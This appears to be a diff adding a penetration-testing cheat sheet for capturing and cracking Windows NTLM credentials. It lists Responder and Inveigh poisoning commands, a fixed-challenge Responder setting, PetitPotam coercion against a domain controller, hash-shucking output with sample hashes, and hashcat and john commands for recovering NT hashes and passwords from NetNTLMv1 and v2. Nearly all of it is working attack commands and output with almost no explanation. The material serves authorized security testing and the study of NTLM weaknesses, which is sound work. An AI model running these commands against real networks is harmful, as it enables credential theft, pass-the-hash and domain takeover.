@@ -1,0 +1,26 @@
+reg query HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v lmcompatibilitylevel
+HTTPS = On
+DNS = On
+LDAP = On
+; Custom challenge.
+; Use "Random" for generating a random challenge for each requests (Default)
+Challenge = 1122334455667788
+PetitPotam.exe Responder-IP DC-IP # Patched around August 2021
+PetitPotam.py -u Username -p Password -d Domain -dc-ip DC-IP Responder-IP DC-IP # Not patched for authenticated users
+$ php shucknt.php -f tokens-samples.txt -w pwned-passwords-ntlm-reversed-ordered-by-hash-v8.bin
+10 hashes-challenges analyzed in 3 seconds, with 8 NT-Hash instantly broken for pass-the-hash and 1 that can be broken via crack.sh for free.
+[INPUT] ycam::ad:DEADC0DEDEADC0DE00000000000000000000000000000000:70C249F75FB6D2C0AC2C2D3808386CCAB1514A2095C582ED:1122334455667788
+[NTHASH-SHUCKED] 93B3C62269D55DB9CA660BBB91E2BD0B
+username::hostname:response:response:challenge -> NTHASH:response
+NTHASH:F35A3FE17DCB31F9BE8A8004B3F310C150AFA36195554972
+username::hostname:lmresponse+0padding:ntresponse:challenge -> $NETNTLM$challenge$ntresponse
+$NETNTLM$DEADC0DEDEADC0DE$507E2A2131F4AF4A299D8845DE296F122CA076D49A80476E
+john --format=netntlm hash.txt
+hashcat -m 5500 -a 3 hash.txt # for NetNTLMv1(-ESS/SSP) to plaintext (for user account)
+hashcat -m 27000 -a 0 hash.txt nthash-wordlist.txt # for NetNTLMv1(-ESS/SSP) to NT-hash (for user and computer account, depending on nthash-wordlist quality)
+hashcat -m 14000 -a 3 inputs.txt --hex-charset -1 /usr/share/hashcat/charsets/DES_full.hcchr ?1?1?1?1?1?1?1?1 # for NetNTLMv1(-ESS/SSP) to DES-keys (KPA-attack) of user/computer account with 100% success rate, then regenerate NT-hash with these DES-keys on https://shuck.sh/converter.php.
+sudo ./Responder.py -I eth0 -wfrd -P -v
+.\inveighzero.exe -FileOutput Y -NBNS Y -mDNS Y -Proxy Y -MachineAccounts Y -DHCPv6 Y -LLMNRv6 Y [-Elevated N]
+Invoke-Inveigh [-IP '10.10.10.10'] -ConsoleOutput Y -FileOutput Y -NBNS Y –mDNS Y –Proxy Y -MachineAccounts Y
+john --format=netntlmv2 hash.txt
+hashcat -m 5600 -a 3 hash.txt
